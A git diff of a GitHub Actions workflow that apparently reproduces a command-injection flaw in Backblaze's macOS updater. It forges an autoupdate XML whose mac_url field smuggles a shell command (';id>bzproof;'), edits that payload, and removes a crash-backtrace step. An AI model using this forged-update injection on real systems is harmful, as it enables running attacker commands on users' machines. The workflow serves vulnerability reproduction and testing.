@@ -71,7 +71,7 @@ jobs:
           s = live.decode("utf-8")
           assert "<autoupdate" in s
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
-          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x&quot;;id&gt;bzproof;&quot;.zip'
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#&quot;;id&gt;bzproof;&quot;.zip'
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
           pathlib.Path("forged-clientversion.xml").write_text(s2)
           print("changed lines:")
@@ -118,22 +118,6 @@ jobs:
           sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/*.log; do echo "=== $f"; cat "$f"; done' > "$WORK/bztransmit_logs.txt" 2>&1 || true
           tail -200 "$WORK/bztransmit_logs.txt" || true
 
-      - name: Backtrace on crash (lldb)
-        if: always()
-        run: |
-          set +e
-          WORK="$RUNNER_TEMP/issue5"
-          cd "$WORK/work"
-          LLDB="$(xcrun -f lldb 2>/dev/null || command -v lldb)"
-          echo "LLDB=$LLDB"
-          printf 'run\nthread backtrace all\nquit\n' | sudo -n "$LLDB" -- /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > "$WORK/lldb.txt" 2>&1
-          echo "lldb rc=$?"
-          tail -200 "$WORK/lldb.txt"
-          echo "----- crash reports -----"
-          sudo find /Users/runner/Library/Logs/DiagnosticReports /Library/Logs/DiagnosticReports -maxdepth 2 -type f -mmin -10 2>/dev/null | head -10 || true
-          CR=$(sudo ls -t /Users/runner/Library/Logs/DiagnosticReports/bztransmit* 2>/dev/null | head -1 || true)
-          if [ -n "$CR" ]; then sudo head -c 6000 "$CR" > "$WORK/crash.ips" || true; head -c 3000 "$WORK/crash.ips" || true; fi
-
       - name: Upload artifacts
         if: always()
         uses: actions/upload-artifact@v4
@@ -146,5 +130,3 @@ jobs:
             ${{ runner.temp }}/issue5/zip.sha256
             ${{ runner.temp }}/issue5/forged.sha256
             ${{ runner.temp }}/issue5/bztransmit_logs.txt
-            ${{ runner.temp }}/issue5/lldb.txt
-            ${{ runner.temp }}/issue5/crash.ips
